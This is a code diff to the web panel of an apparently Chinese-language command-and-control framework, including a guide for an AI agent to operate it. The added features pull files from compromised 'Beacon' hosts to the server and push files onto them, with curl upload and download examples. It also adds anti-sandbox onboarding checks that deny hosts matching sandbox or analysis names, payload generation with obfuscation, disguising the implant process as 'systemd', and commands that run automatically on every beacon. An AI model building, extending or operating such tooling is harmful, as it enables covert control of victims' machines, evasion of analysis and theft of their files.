@@ -9,6 +9,7 @@ import remarkBreaks from 'remark-breaks'
 const NAV = [
   ['overview', 'Beacon', '◈'],
   ['deploy', '监听与载荷', '◉'],
+  ['files', '文件管理', '▣'],
   ['ai-agent', 'AI 模式', '⌁'],
   ['notebooks', '记事本', '▤'],
   ['approvals', '审批', '◷'],
@@ -93,9 +94,96 @@ Content-Type: application/json
 - group.batch_dispatch          参数 group_id, tasks
 - auto.global.set               设置所有 Beacon 上线时执行的全局自动命令
 - payload.generate              参数 listener_id, name, settings...
+- payload.generate_registration 生成注册载荷；参数 listener_id, max_instances, settings...
+- payload.generate_onetime      生成一次性身份载荷；参数 listener_id, settings...
+- onboard.rules.list            查看上线校验规则
+- onboard.rules.add             添加上线校验规则
+- onboard.rules.update          修改上线校验规则
+- onboard.rules.delete          删除上线校验规则
+- onboard.registrations.list    查看已注册实例
+- file.artifact.list            查看服务端文件列表
+- file.artifact.show            查看文件元数据
+- file.artifact.delete          删除服务端文件
+- file.ticket.list              查看文件传输 Ticket
+- file.ticket.create            新增文件传输 Ticket（可为每个 Ticket 单独设置 allowed_ips）
+- file.ticket.update            修改文件传输 Ticket
+- file.ticket.delete            删除文件传输 Ticket
+- file.ticket.delete_invalid    一键删除所有失效文件传输 Ticket
+- file.settings.get             查看文件管理设置
+- file.settings.set             修改文件管理设置
+- file.collect                  收集目标文件到服务端；参数 beacon_id, path
+- file.push                     下发服务端文件到目标；参数 beacon_id, artifact_id, path
 - listener.create               参数 protocol, host, port, public_host
 - listener.start/restart/stop/remove
 - approval.approve/reject       只能由 Human 或 AI Approval Token 调用
+
+五-A、上线校验规则管理
+- AI 可以通过 c2_action 管理“监听与载荷 → 载荷工坊 → 上线校验”里的规则。
+- 先用 plugin.list kind=server 查看可用插件，过滤 manifest.onboarding=true 的插件。
+- 规则字段：name、plugin、allow_pattern、deny_pattern、threshold_operator、threshold_value、enabled。
+- 不再需要“校验对象”字段；校验对象由 plugin 对应的载荷端 Python 代码定义。
+- 允许和拒绝正则属于同一条规则，必须同时满足：命中拒绝则失败；允许非空但未命中则失败。
+- 数值阈值支持 >、>=、<、<=、==、!=；仅数值型插件使用。
+- 查看规则：
+  {"action":"onboard.rules.list","args":{}}
+- 添加规则：
+  {"action":"onboard.rules.add","args":{"name":"CPU 下限","plugin":"onboard_cpu","allow_pattern":"","deny_pattern":"","threshold_operator":">=","threshold_value":2,"enabled":true}}
+- 修改规则：
+  {"action":"onboard.rules.update","args":{"rule_id":"rule_xxx","enabled":false}}
+- 删除规则：
+  {"action":"onboard.rules.delete","args":{"rule_id":"rule_xxx"}}
+- per_action 模式下 AI 添加、修改、删除规则会进入审批；拿到 approval_required 后等待人类审批，不要重复提交同一操作。
+- AI 不应伪造规则执行结果；应通过 onboard.rules.list 核对修改后的实际状态。
+
+五-B、文件管理
+- AI 可以完成两类目标端文件传输：
+  1. file.collect：让目标 Beacon/客户端把指定本地文件上传到服务端文件管理。
+  2. file.push：让目标 Beacon/客户端从服务端文件管理下载指定 artifact 到目标路径。
+- AI 可以查看服务端文件列表和路径：file.artifact.list / file.artifact.show。
+- 服务端文件路径字段为 storage_folder + storage_filename，页面显示为 /<storage_folder>/<storage_filename>，其中文件名统一以 .file 结尾。
+- AI 可以创建上传或下载 Ticket；Ticket 不绑定 artifact_id，上传 Ticket 只给 /u/<ticket>/，下载 Ticket 只给 /d/<ticket>/。
+- AI 不应把文件内容或大文件 Base64 放进模型上下文；文件传输只返回 artifact_id、大小、SHA-256、任务 ID 和状态。
+- 文件管理是“监听与载荷”后的独立页面，负责服务端文件、61325 随机传输路径、IP 白名单和浏览器上传/下载。
+- 文件存储由服务端生成随机 folder，实际文件名统一为“原文件名.file”。
+- 上传 Ticket 只需要一个 URL：/u/<upload-ticket>/。
+- 下载 Ticket 的基础 URL：/d/<download-ticket>/。
+- 真实下载 URL：/d/<download-ticket>/<服务端文件列表中的随机folder>/<原文件名>.file。
+- 上传时使用 PUT /u/<upload-ticket>/，并通过 X-File-Name 头提供原始文件名；服务端自动生成随机文件夹和 .file 文件名。
+- 下载时使用 GET /d/<ticket>/<folder>/<filename>.file；folder 和 filename 来自服务端文件列表，文件不存在或路径非法返回 401 + 0 字节。
+- Ticket 不绑定 artifact_id；上传 Ticket 上传成功后才生成 folder 和 filename，下载 Ticket 只提供下载入口，实际文件路径由调用方追加。
+- 每个 Ticket 独立保存 allowed_ips；修改一个 Ticket 不影响其他 Ticket。删除 Ticket 即立即失效，没有撤销操作。
+- Ticket 使用次数：max_uses=1 表示一次性；max_uses>1 表示允许使用 N 次；max_uses=0 表示无限次数。上传一个文件或下载一个文件各算一次，used_count 达到 max_uses 后 Ticket 失效。
+- Ticket 有效期：ttl_seconds>0 表示在该秒数后过期；ttl_seconds=0（expires_at=0）表示无限有效期。无限次数和无限有效期是两个独立选项。
+- 状态：新建且未使用时显示“成功”；使用后但未达到上限显示“已使用 x/N”；达到上限、过期或被平台判定 invalid 时显示“失效”。
+- 查看文件：
+  {"action":"file.artifact.list","args":{}}
+- 查看单个文件：
+  {"action":"file.artifact.show","args":{"artifact_id":"file_xxx"}}
+- 收集目标文件到服务端（内部自动创建 upload Ticket）：
+  {"action":"file.collect","args":{"beacon_id":"beacon_xxx","path":"/tmp/file.txt"}}
+- 将服务端文件下发到目标（内部自动创建 download Ticket）：
+  {"action":"file.push","args":{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","path":"/tmp/file.txt"}}
+- 新增上传 Ticket：
+  {"action":"file.ticket.create","args":{"direction":"upload","max_bytes":1024,"max_uses":1,"ttl_seconds":600,"allowed_ips":["192.0.2.0/24"]}}
+- 新增下载 Ticket（不绑定文件）：
+  {"action":"file.ticket.create","args":{"direction":"download","max_bytes":1048576,"max_uses":3,"ttl_seconds":600,"allowed_ips":["192.0.2.0/24"]}}
+- 下载 Ticket 返回 /d/<download-ticket>/。执行下载时把服务端文件列表中的 /<随机文件夹>/<原文件名>.file 追加到该 URL 后面。
+- 下载 curl 示例：
+  curl -fL -o "保存文件名" "http://server:61325/d/<download-ticket>/<随机文件夹>/<原文件名>.file"
+- 上传 curl 示例：
+  curl -fS -X PUT -H "X-File-Name: 原文件名" --data-binary @本地文件 "http://server:61325/u/<upload-ticket>/"
+- 修改 Ticket：
+  {"action":"file.ticket.update","args":{"ticket_id":"ft_xxx","allowed_ips":["10.0.0.0/8"],"max_uses":5,"ttl_seconds":900}}
+- 删除 Ticket：
+  {"action":"file.ticket.delete","args":{"ticket_id":"ft_xxx"}}
+- 一键移除所有失效 Ticket：
+  {"action":"file.ticket.delete_invalid","args":{}}
+- 文件最大大小、有效期、失效次数、无限次数和无限有效期都在每个 Ticket 创建/编辑时单独设置；全局传输设置不再保存最大大小和 Ticket 有效期。
+- 文件管理设置：
+  {"action":"file.settings.get","args":{}}
+  {"action":"file.settings.set","args":{"ip_allowlist":["0.0.0.0/0"],"allow_browser_upload":true,"payload_download_ip_restricted":true}}
+- 61325 只接受有效随机 Ticket；错误路径、错误 Token、过期 Ticket、IP 不在白名单统一返回 401 + 0 字节。
+- 浏览器上传和下载走控制面认证接口，不直接把文件内容交给 AI；AI 不应把大文件 Base64 放进模型上下文。
 
 六、常见任务流程
 1. AI 先查在线 Beacon:
@@ -145,11 +233,15 @@ Content-Type: application/json
 - killtask: {"task_id":"task_xxx"}
 - settings: {"fast_interval":4,"slow_interval":20,"current_interval":7,"jitter":0.1,"finish_delay":2,"max_concurrent_tasks":3}
   settings 未提供的字段保持原值
-- upgrade: {"host":"192.0.2.10","port":9001,"protocol":"tcp","key":"<base64 32字节>","token":"<可选>"}
+- upgrade: {"host":"10.0.0.5","port":9001,"protocol":"tcp","key":"<base64 32字节>","token":"<可选>"}
 - fork: {}
 - masquerade: {"new_name":"systemd"}  # Linux：伪装当前 Beacon 进程名
 
 九、AI 审批规则
+- AI 每次调用 c2_action 必须携带 note 备注字段，简明说明“这一步要做什么、为什么做、预期结果”。
+- note 仅供审批员审核，不会写入 args，不会被下发到载荷。
+- 审批列表会直接显示备注；点开审批详情可同时查看备注和完整执行命令/参数。
+- 审批员应检查备注与实际命令是否一致，不一致时应拒绝并返回建议。
 - all_allow: AI Worker 可以直接执行写操作
 - per_action: AI Worker 写操作返回 approval_required
 - AI Worker 不能调用 approval.approve/reject
@@ -298,7 +390,7 @@ class ApprovalRequiredError extends Error {
 async function action(name, args = {}) {
   const res = await fetch('/api/action', {
     method: 'POST',
-    headers: { 'Content-Type': 'application/json', 'X-PyExec-Auth': sessionStorage.getItem('pyexec_token') || '' },
+    headers: { 'Content-Type': 'application/json', 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' },
     body: JSON.stringify({ action: name, args }),
   })
   if (res.status === 401) throw new Error('Token 无效或连接被拒绝')
@@ -371,10 +463,10 @@ function Status({ status }) {
 
 function splitServer(server) {
   try {
-    const url = new URL(server || 'http://127.0.0.1:18080')
-    return { scheme: url.protocol.replace(':', '') || 'http', host: url.hostname || '127.0.0.1', port: url.port || '18080' }
+    const url = new URL(server || 'http://127.0.0.1:61324')
+    return { scheme: url.protocol.replace(':', '') || 'http', host: url.hostname || '127.0.0.1', port: url.port || '61324' }
   } catch {
-    return { scheme: 'http', host: '127.0.0.1', port: '18080' }
+    return { scheme: 'http', host: '127.0.0.1', port: '61324' }
   }
 }
 
@@ -383,7 +475,7 @@ function ConfigGate({ children }) {
   const [connected, setConnected] = useState(false)
   const [scheme, setScheme] = useState('http')
   const [host, setHost] = useState('127.0.0.1')
-  const [port, setPort] = useState('18080')
+  const [port, setPort] = useState('61324')
   const [token, setToken] = useState('')
   const [error, setError] = useState('')
   const [busy, setBusy] = useState(false)
@@ -408,7 +500,7 @@ function ConfigGate({ children }) {
       const result = await check.json()
       if (!result.ok) throw new Error(result.error || '连接失败')
       const saved = await fetch('/api/config', {
-        method: 'POST', headers: { 'Content-Type': 'application/json', 'X-PyExec-Auth': token },
+        method: 'POST', headers: { 'Content-Type': 'application/json', 'X-Client-Key': token },
         body: JSON.stringify({ server, token }),
       })
       const savedResult = await saved.json()
@@ -428,7 +520,7 @@ function ConfigGate({ children }) {
       <div className="connect-fields">
         <label>协议<select value={scheme} onChange={e => setScheme(e.target.value)}><option value="http">HTTP</option><option value="https">HTTPS</option></select></label>
         <label>服务端 IP / 主机<input value={host} onChange={e => setHost(e.target.value)} placeholder="192.0.2.10" autoFocus /></label>
-        <label>端口<input value={port} onChange={e => setPort(e.target.value)} placeholder="18080" /></label>
+        <label>端口<input value={port} onChange={e => setPort(e.target.value)} placeholder="61324" /></label>
       </div>
       <label>Token<input type="password" value={token} onChange={e => setToken(e.target.value)} placeholder="Human / AI / AI Approval Token" /></label>
       {error && <div className="banner error">{error}</div>}
@@ -476,6 +568,7 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
   const [fleetMsg, setFleetMsg] = useState('')
   const [groupFilter, setGroupFilter] = useState('all')
   const [selectedGroupId, setSelectedGroupId] = useState('')
+  const [creatingGroup, setCreatingGroup] = useState(false)
   const [groupName, setGroupName] = useState('')
   const [groupBeaconIds, setGroupBeaconIds] = useState([])
   const [groupBatchText, setGroupBatchText] = useState('')
@@ -508,15 +601,24 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
   const onPageScroll = (event) => { pageScrollRef.current = event.currentTarget.scrollTop }
 
   const loadGroupEditor = (group) => {
+    setCreatingGroup(false)
     setSelectedGroupId(group?.id || '')
     setGroupName(group?.name || '')
     setGroupBeaconIds(group?.beacon_ids || [])
     setGroupBatchText((group?.batch_tasks || group?.auto_tasks || []).map(t => t.command || t.plugin).join('\n'))
     setGroupMsg('')
   }
+  const startNewGroup = () => {
+    setCreatingGroup(true)
+    setSelectedGroupId('')
+    setGroupName('新分组')
+    setGroupBeaconIds([])
+    setGroupBatchText('')
+    setGroupMsg('')
+  }
   useEffect(() => {
-    if (!selectedGroupId && groups.length) loadGroupEditor(groups[0])
-  }, [groups, selectedGroupId])
+    if (!selectedGroupId && groups.length && !creatingGroup) loadGroupEditor(groups[0])
+  }, [groups, selectedGroupId, creatingGroup])
   useEffect(() => {
     setGlobalRows((globalAuto?.tasks || []).map(task => task.command || task.plugin))
   }, [globalAuto])
@@ -525,9 +627,11 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
     setGroupMsg('')
     try {
       const payload = { name: groupName.trim() || '未命名分组', beacon_ids: groupBeaconIds, batch_tasks: autoTasksFromText(groupBatchText) }
+      const wasCreating = !selectedGroupId || creatingGroup
       const saved = selectedGroupId ? await action('group.update', { group_id: selectedGroupId, ...payload }) : await action('group.create', payload)
+      setCreatingGroup(false)
       setSelectedGroupId(saved.id)
-      setGroupMsg(selectedGroupId ? '分组已更新' : '分组已创建')
+      setGroupMsg(wasCreating ? '分组已创建' : '分组已更新')
       await refresh()
     } catch (err) { setGroupMsg(err.message) }
   }
@@ -535,7 +639,7 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
     if (!selectedGroupId) return
     try {
       await action('group.delete', { group_id: selectedGroupId })
-      setSelectedGroupId(''); setGroupName(''); setGroupBeaconIds([]); setGroupBatchText(''); setGroupMsg('分组已删除')
+      setCreatingGroup(false); setSelectedGroupId(''); setGroupName(''); setGroupBeaconIds([]); setGroupBatchText(''); setGroupMsg('分组已删除')
       if (groupFilter === selectedGroupId) setGroupFilter('all')
       await refresh()
     } catch (err) { setGroupMsg(err.message) }
@@ -630,20 +734,22 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
     <Panel title={showStashed ? '收纳区' : 'Beacon'} eyebrow={showStashed ? 'STASHED BEACONS' : 'FLEET'} right={<div className="quick-buttons"><select value={groupFilter} onChange={e => setGroupFilter(e.target.value)}><option value="all">全部 Beacon</option>{groups.map(group => <option key={group.id} value={group.id}>{group.name} ({group.beacon_ids?.length || 0})</option>)}</select><button className={showStashed ? 'primary' : 'ghost'} onClick={() => setShowStashed(v => !v)}>{showStashed ? '返回 Beacon' : `收纳区 ${stashedBeacons.length}`}</button></div>} className="beacon-table">
       {showStashed ? <div className="stashed-roster">
         <div className="stashed-head"><span>收纳区</span><small>{stashedBeacons.length} BEACONS</small></div>
-        {stashedBeacons.map(b => <div className="stashed-row" key={b.id}>
-          <button className="link stashed-host" onClick={() => openBeacon(b.id)}>{b.hostname}</button>
-          <span className="stashed-user">{b.username || '—'}</span>
-          <span className="mono stashed-time" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
-          <span className="stashed-note">{b.note || '无备注'}</span>
-          <Status status={b.status} />
-          <span className="row-actions"><button className="link" onClick={() => openNote(b)}>备注</button><button className="link" onClick={() => setStash(b, false)}>恢复</button></span>
-        </div>)}
-        {!stashedBeacons.length && <div className="empty">收纳区为空</div>}
+        <div className="table">
+          <div className="tr th"><span>主机</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>最后心跳</span><span>操作</span></div>
+          {stashedBeacons.map(b => <div className="tr beac-row" key={b.id} role="button" tabIndex={0} onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)}>
+            <span className="host-cell"><span className="host-line"><span>{b.hostname}</span></span>{b.note && <small>{b.note}</small>}</span>
+            <span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
+            <span className="mono">{b.heartbeat_interval != null ? `${Math.round(b.heartbeat_interval)}s` : '—'}</span>
+            <span><Status status={b.status} /></span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
+            <span className="row-actions"><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, false) }}>恢复</button></span>
+          </div>)}
+          {!stashedBeacons.length && <div className="empty">收纳区为空</div>}
+        </div>
       </div> : <div className="table">
-        <div className="tr th"><span>主机</span><span>用户名</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>最后心跳</span><span>操作</span></div>
+        <div className="tr th"><span>主机</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>最后心跳</span><span>操作</span></div>
         {visibleBeacons.map(b => <div className={`tr beac-row ${dragOverBeaconId === b.id ? 'drag-over' : ''}`} key={b.id} role="button" tabIndex={0} draggable onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)} onDragStart={e => { setDragBeaconId(b.id); e.dataTransfer.effectAllowed = 'move' }} onDragOver={e => { if (dragBeaconId) { e.preventDefault(); setDragOverBeaconId(b.id) } }} onDragLeave={() => setDragOverBeaconId('')} onDrop={e => { e.preventDefault(); if (dragBeaconId) reorderBeacon(dragBeaconId, b.id) }} onDragEnd={() => { setDragBeaconId(''); setDragOverBeaconId('') }}>
           <span className="host-cell"><span className="host-line"><span className="beacon-drag-handle" title="拖动调整显示顺序">⋮⋮</span><span>{b.hostname}</span></span>{b.note && <small>{b.note}</small>}</span>
-          <span>{b.username || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
+          <span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
           <span className="mono">{b.heartbeat_interval != null ? `${Math.round(b.heartbeat_interval)}s` : '—'}</span>
           <span><Status status={b.status} /></span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
           <span className="row-actions"><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, true) }}>收纳</button></span>
@@ -653,15 +759,15 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
     </Panel>
 
     <div className="beacon-admin-grid">
-      <Panel title="分组设置" eyebrow="BEACON GROUPS">
+      <Panel title="分组管理" eyebrow="BEACON GROUPS">
         <div className="group-manager-inline">
           <div className="group-sidebar">
-            <button className="primary" onClick={() => loadGroupEditor({ name: '新分组', beacon_ids: [], batch_tasks: [] })}>＋ 新建分组</button>
+            <button className="primary" onClick={startNewGroup}>＋ 新建分组</button>
             <div className="group-list">{groups.map(group => <button key={group.id} className={`group-row ${selectedGroupId === group.id ? 'active' : ''}`} onClick={() => loadGroupEditor(group)}><strong>{group.name}</strong><small>{group.beacon_ids?.length || 0} Beacons · {(group.batch_tasks || group.auto_tasks || []).length} Batch</small></button>)}{!groups.length && <div className="empty">还没有分组</div>}</div>
           </div>
           <div className="group-editor">
             <label className="group-field">分组名称<input value={groupName} onChange={e => setGroupName(e.target.value)} placeholder="例如：生产区 / DMZ / 财务终端" /></label>
-            <div className="group-field"><span>加入分组的 Beacon</span><div className="group-beacon-picker">{beacons.map(beacon => <label key={beacon.id}><input type="checkbox" checked={groupBeaconIds.includes(beacon.id)} onChange={() => toggleGroupBeacon(beacon.id)} /><span className="group-beacon-label"><strong>{beacon.hostname}</strong><em>{beacon.note || '无备注'}</em></span><small>{beacon.platform} · {beacon.status}</small></label>)}</div></div>
+            <div className="group-field"><span>加入分组的 Beacon</span><div className="group-beacon-picker">{beacons.filter(beacon => !beacon.stashed).map(beacon => <label key={beacon.id}><input type="checkbox" checked={groupBeaconIds.includes(beacon.id)} onChange={() => toggleGroupBeacon(beacon.id)} /><span className="group-beacon-label"><strong>{beacon.hostname}</strong><em>{beacon.note || '无备注'}</em></span><small>{beacon.platform} · {beacon.status}</small></label>)}</div></div>
             <label className="group-field">批量下发命令（每行一条）<textarea value={groupBatchText} onChange={e => setGroupBatchText(e.target.value)} placeholder={"pwd\nls /tmp\nwhoami"} /></label>
             <div className="hint">分组只负责成员管理和手动批量下发；所有 Beacon 的自动命令在右侧统一设置。</div>
             {groupMsg && <div className="banner info">{groupMsg}</div>}
@@ -670,7 +776,7 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
         </div>
       </Panel>
 
-      <Panel title="自动命令设置" eyebrow="GLOBAL AUTO / ALL BEACONS" right={<span className="micro">ALL BEACONS</span>}>
+      <Panel title="自动命令管理" eyebrow="GLOBAL AUTO / ALL BEACONS" right={<span className="micro">ALL BEACONS</span>}>
         <div className="global-auto-editor">
           <div className="hint">默认对所有 Beacon 生效，不看分组。任何 Beacon 重新上线时都会按这里的顺序串行执行。</div>
           <div className="global-auto-list">
@@ -699,6 +805,7 @@ function Deployment({ protocols, listeners, refresh }) {
     <div className="deploy-stack">
       <Listeners protocols={protocols} listeners={listeners} refresh={refresh} embedded />
       <Payloads listeners={listeners} embedded />
+      <Onboarding embedded />
     </div>
   </div>
 }
@@ -739,10 +846,100 @@ function Listeners({ protocols, listeners, refresh, embedded = false }) {
   return <div className="page"><header className="page-head"><div><div className="eyebrow">TRANSPORT PLUGINS</div><h1>监听器</h1><p>协议插件创建监听器；协议与端口独立配置。</p></div></header>{msg && <Banner text={msg} />}{body}</div>
 }
 
+function Onboarding({ embedded = false }) {
+  const [rules, setRules] = useState([])
+  const [verifierPlugins, setVerifierPlugins] = useState([])
+  const [msg, setMsg] = useState('')
+  const [busy, setBusy] = useState(false)
+  const emptyRule = { id: '', name: '', plugin: '', allow_pattern: '', deny_pattern: '', threshold_operator: '>=', threshold_value: '', enabled: true }
+  const [draft, setDraft] = useState(emptyRule)
+  const load = useCallback(async () => {
+    try {
+      const [r, plugins] = await Promise.all([action('onboard.rules.list'), action('plugin.list', { kind: 'server' })])
+      const onboardingPlugins = (plugins || []).filter(p => (p.manifest || {}).onboarding)
+      setRules(r || [])
+      setVerifierPlugins(onboardingPlugins)
+      setDraft(prev => ({ ...prev, plugin: prev.plugin || onboardingPlugins[0]?.name || '' }))
+    } catch (err) { setMsg(err.message) }
+  }, [])
+  useEffect(() => { load() }, [load])
+  const editRule = (rule) => setDraft({ ...emptyRule, ...rule, threshold_operator: rule.threshold_operator || '>=', threshold_value: rule.threshold_value ?? rule.min_value ?? '' })
+  const resetRule = () => setDraft(emptyRule)
+  const saveRule = async () => {
+    if (!draft.name.trim()) { setMsg('请填写规则名称'); return }
+    setBusy(true); setMsg('')
+    try {
+      const payload = {
+        name: draft.name.trim(), plugin: draft.plugin,
+        allow_pattern: draft.allow_pattern || '', deny_pattern: draft.deny_pattern || '',
+        threshold_operator: draft.threshold_operator || '>=',
+        threshold_value: draft.threshold_value === '' ? '' : Number(draft.threshold_value),
+        enabled: !!draft.enabled,
+      }
+      if (draft.id) await action('onboard.rules.update', { rule_id: draft.id, ...payload })
+      else await action('onboard.rules.add', payload)
+      setMsg(draft.id ? '校验规则已更新' : '校验规则已添加'); resetRule(); await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const deleteRule = async (id) => {
+    try { await action('onboard.rules.delete', { rule_id: id }); if (draft.id === id) resetRule(); setMsg('校验规则已删除'); await load() }
+    catch (err) { setMsg(err.message) }
+  }
+  const toggleRule = async (rule) => {
+    try {
+      await action('onboard.rules.update', { rule_id: rule.id, enabled: !rule.enabled })
+      setMsg(rule.enabled ? '校验规则已停止' : '校验规则已启用')
+      await load()
+    } catch (err) { setMsg(err.message) }
+  }
+  const pluginName = (name) => verifierPlugins.find(p => p.name === name)?.display_name || name || '—'
+  const body = <div className="two-col narrow-left">
+    <Panel title="添加校验规则" eyebrow="ONBOARDING RULE BUILDER">
+      <div className="form">
+        <label>规则名称<input value={draft.name} onChange={e => setDraft({ ...draft, name: e.target.value })} placeholder="例如：沙箱环境限制" /></label>
+        <label>校验插件<select value={draft.plugin} onChange={e => setDraft({ ...draft, plugin: e.target.value })}>
+          {verifierPlugins.map(p => <option value={p.name} key={p.name}>{p.display_name || p.name}</option>)}
+        </select></label>
+        <label>允许正则（命中才允许，留空不限制）<textarea value={draft.allow_pattern} onChange={e => setDraft({ ...draft, allow_pattern: e.target.value })} placeholder="例如 ^192\\.168\\. 或 production" /></label>
+        <label>拒绝正则（命中直接拒绝，留空不限制）<textarea value={draft.deny_pattern} onChange={e => setDraft({ ...draft, deny_pattern: e.target.value })} placeholder="例如 (?i)/(sandbox|sample|analysis)" /></label>
+        <label>数值阈值（可选）
+          <div className="threshold-row">
+            <select value={draft.threshold_operator} onChange={e => setDraft({ ...draft, threshold_operator: e.target.value })}>
+              <option value=">">大于 &gt;</option><option value=">=">大于等于 ≥</option>
+              <option value="<">小于 &lt;</option><option value="<=">小于等于 ≤</option>
+              <option value="==">等于 =</option><option value="!=">不等于 ≠</option>
+            </select>
+            <input type="number" value={draft.threshold_value} onChange={e => setDraft({ ...draft, threshold_value: e.target.value })} placeholder="例如 2 / 1024 / 300" />
+          </div>
+        </label>
+        <div className="modal-actions"><button className="ghost" onClick={resetRule}>清空</button><button className="primary" onClick={saveRule} disabled={busy}>{draft.id ? '保存修改' : '添加上线校验规则'}</button></div>
+      </div>
+    </Panel>
+    <Panel title="当前规则" eyebrow="ACTIVE PLUGIN RULES" right={<button className="ghost" onClick={load}>刷新规则</button>}>
+      {msg && <Banner text={msg} />}
+      <div className="table">
+        <div className="tr th"><span>名称</span><span>校验插件</span><span>允许 / 拒绝</span><span>状态</span><span>操作</span></div>
+        {rules.map(rule => <div className="tr" key={rule.id}>
+          <span>{rule.name}</span>
+          <span className="mono">{pluginName(rule.plugin)}</span>
+          <span className="mono">允许：{(rule.allow_pattern || '—').slice(0, 52)}<br />拒绝：{(rule.deny_pattern || '—').slice(0, 52)}{rule.threshold_value !== undefined && rule.threshold_value !== '' ? <><br />阈值：{rule.threshold_operator || '>='} {rule.threshold_value}</> : null}</span>
+          <span><Status status={rule.enabled ? 'online' : 'stopped'} /></span>
+          <span className="quick-buttons"><button className="link" onClick={() => editRule(rule)}>编辑</button><button className="link" onClick={() => toggleRule(rule)}>{rule.enabled ? '停止' : '启用'}</button><button className="link danger" onClick={() => deleteRule(rule.id)}>删除</button></span>
+        </div>)}
+        {!rules.length && <div className="empty">没有校验规则；注册仍会执行空探针并进入 verify 阶段，随后下发 id/token，再由 online 下发正式载荷。</div>}
+      </div>
+    </Panel>
+  </div>
+  if (embedded) return <section className="overview-module"><div className="overview-module-head"><div><div className="eyebrow">ONLINE VERIFICATION PLUGIN</div><h2>上线校验</h2></div></div>{body}</section>
+  return <div className="page onboarding-page"><header className="page-head"><div><div className="eyebrow">ONLINE VERIFICATION PLUGIN</div><h1>上线校验<span>_</span></h1><p>注册载荷上线前执行动态反沙箱与运行环境校验。</p></div><button className="ghost" onClick={load}>刷新</button></header>{body}</div>
+}
+
 function Payloads({ listeners, embedded = false }) {
   const [listenerId, setListenerId] = useState(listeners[0]?.id || '')
-  const [name, setName] = useState('单阶段载荷')
-  const [opts, setOpts] = useState({ fast_interval: 5, slow_interval: 30, finish_delay: 5, jitter: 0.2, max_concurrent_tasks: 8 })
+  const [payloadType, setPayloadType] = useState('registration')
+  const [maxInstances, setMaxInstances] = useState(3)
+  const [name, setName] = useState('注册载荷')
+  const [opts, setOpts] = useState({ fast_interval: 5, slow_interval: 30, finish_delay: 5, jitter: 0.2, max_concurrent_tasks: 8, fallback_after_seconds: 300 })
   const [generated, setGenerated] = useState(null)
   const [obfBusy, setObfBusy] = useState('')
   const [msg, setMsg] = useState('')
@@ -750,8 +947,12 @@ function Payloads({ listeners, embedded = false }) {
   const generate = async (e) => {
     e.preventDefault()
     try {
-      const p = await action('payload.generate', { listener_id: listenerId, name, public_url: window.location.origin.replace(/:\d+$/, ':18080'), ...opts })
-      setGenerated(p); setMsg('载荷已生成。载荷只保留在当前服务端内存中，不写入历史。')
+      const base = { name, public_url: `http://${window.location.hostname}:61325`, ...opts }
+      let p
+      if (payloadType === 'registration') p = await action('payload.generate_registration', { ...base, listener_id: listenerId, max_instances: Number(maxInstances || 3) })
+      else p = await action('payload.generate_onetime', { ...base, listener_id: listenerId })
+      setGenerated(p)
+      setMsg(payloadType === 'registration' ? '注册载荷已生成；目标首次运行会进行身份注册和上线校验。' : '一次性身份载荷已生成；身份牌只能成功上线一次。')
     } catch (err) { setMsg(err.message) }
   }
   const toggleObfuscation = async (method) => {
@@ -768,7 +969,9 @@ function Payloads({ listeners, embedded = false }) {
   const body = <div className="two-col narrow-left">
     <Panel title="生成载荷" eyebrow="BUILD">
       <form className="form" onSubmit={generate}>
-        <label>监听器<select value={listenerId} onChange={e => setListenerId(e.target.value)}>{listeners.map(l => <option value={l.id} key={l.id}>{l.protocol} / {l.public_host}:{l.port}</option>)}</select></label>
+        <label>载荷类型<select value={payloadType} onChange={e => { setPayloadType(e.target.value); setName(e.target.value === 'registration' ? '注册载荷' : '一次性身份载荷') }}><option value="registration">注册载荷（动态身份）</option><option value="onetime">一次性身份载荷（只能上线一次）</option></select></label>
+        <label>正式载荷监听器<select value={listenerId} onChange={e => setListenerId(e.target.value)}>{listeners.map(l => <option value={l.id} key={l.id}>{l.protocol} / {l.public_host}:{l.port}</option>)}</select></label>
+        {payloadType === 'registration' && <label>最多注册实例数<input type="number" min="1" max="64" value={maxInstances} onChange={e => setMaxInstances(e.target.value)} /></label>}
         <label>名称<input value={name} onChange={e => setName(e.target.value)} /></label>
         <div className="payload-options">
           <label>快速回连(s)<input type="number" step="0.5" value={opts.fast_interval} onChange={e => setOpts({ ...opts, fast_interval: e.target.value })} /></label>
@@ -776,10 +979,10 @@ function Payloads({ listeners, embedded = false }) {
           <label>聚合窗口(s)<input type="number" step="0.5" value={opts.finish_delay} onChange={e => setOpts({ ...opts, finish_delay: e.target.value })} /></label>
           <label>抖动比例<input type="number" step="0.05" min="0" max="0.9" value={opts.jitter} onChange={e => setOpts({ ...opts, jitter: e.target.value })} /></label>
           <label>最大并发<input type="number" step="1" min="1" max="64" value={opts.max_concurrent_tasks} onChange={e => setOpts({ ...opts, max_concurrent_tasks: e.target.value })} /></label>
